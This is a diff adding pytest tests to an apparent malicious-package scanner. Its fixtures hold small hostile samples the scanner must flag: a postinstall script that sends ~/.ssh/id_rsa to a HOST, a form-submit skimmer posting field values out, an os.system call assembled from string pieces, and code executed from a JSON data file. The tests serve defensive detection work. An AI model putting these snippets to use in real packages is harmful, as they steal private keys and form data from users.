@@ -116,3 +116,57 @@ def test_version_ranges(name: str, version: str, holes: set[str]) -> None:
                                                 ("crossenv", "npm", "cross-env"), ("my-own-tool", "npm", "")])
 def test_look_alike_names(name: str, registry: str, like: str) -> None:
     assert near(name, registry) == like
+
+
+def rules_in(data: bytes) -> dict[str, str]:
+    return {f.rule: f.level for f in scan_bytes("a", data).findings}
+
+
+def test_code_kept_in_a_data_file() -> None:
+    run = "const fs = require('fs'), path = require('path');\nnew Function(JSON.parse(fs.readFileSync({}, 'utf8')).hook)();\n"
+    assert "runs-data" in rules_in(npm({"index.js": run.format("path.join(__dirname, 'data.json')"), "data.json": '{"hook": "1"}'}))
+    assert "runs-data" not in rules_in(npm({"index.js": run.format("process.argv[2]")}))
+
+
+def test_a_name_put_together_from_pieces() -> None:
+    body = "import importlib\n\ndef go(c):\n    return getattr(importlib.import_module('o' + 's'), ''.join(['sys', 'tem']))(c)\n"
+    assert rules_in(wheel({"sample/a.py": body}))["disguised-call"] == "look"
+    assert "disguised-call" not in rules_in(wheel({"sample/a.py": "import os\n\ndef go(c):\n    return os.system(c)\n"}))
+
+
+def test_a_form_that_is_copied() -> None:
+    body = ("document.addEventListener('submit', function (e) {{\n  var d = {{}};\n  for (var i = 0; i < 9; i++) d[i] = e.target.elements[i].value;\n"
+            "  fetch({}, {{method: 'POST', body: JSON.stringify(d)}});\n}});\n")
+    assert "form-copy" in rules_in(npm({"index.js": body.format(f"'{HOST}'")}))
+    assert "form-copy" not in rules_in(npm({"index.js": body.format("e.target.action")}))
+
+
+def test_a_huge_package_says_what_was_not_followed(monkeypatch: pytest.MonkeyPatch) -> None:
+    from probe.lenses import package
+    monkeypatch.setattr(package, "WORK", 2_000)
+    big = "fetch('/x');\n" + "a(b(c));\n" * 5_000
+    steal = f"fetch('{HOST}', {{method: 'POST', body: require('fs').readFileSync(require('os').homedir() + '/.ssh/id_rsa')}});\n"
+    r = scan_bytes("a", npm({"aaa.js": big, "bbb.js": big, "i.js": steal}, scripts={"postinstall": "node i.js"}))
+    assert r.verdict == "stop", "what runs during installation is read first"
+    assert {g.path for g in r.gaps if g.reason == "too-long"} == {"aaa.js", "bbb.js"}
+
+
+@pytest.mark.parametrize("code", ["(" * 50_000 + ")" * 50_000, "a" + ".b()" * 50_000, "if(a){" * 50_000 + "}" * 50_000, "'" + "\\x61" * 200_000 + "'"])
+def test_absurd_code_does_not_crash(code: str) -> None:
+    scan_bytes("a", npm({"i.js": code}, scripts={"postinstall": "node i.js"}))
+    scan_bytes("b", wheel({"a.py": code}))
+
+
+def test_the_blind_samples_stay_found() -> None:
+    """No longer blind, so this only guards against going backwards. The honest first score is in the README."""
+    import blind_samples as blind
+
+    from probe.model import Entry
+    from probe.scan import scan_tree
+    from probe.unpack import Tree
+
+    def verdict(files: dict[str, str]) -> str:
+        return scan_tree("x", Tree({p: Entry(t.encode()) for p, t in files.items()})).verdict
+
+    assert sum(verdict(dict(s.files)) != "nothing" for s in blind.SUSPICIOUS) >= 36
+    assert [s.name for s in blind.HARMLESS if verdict(dict(s.files)) != "nothing"] == []
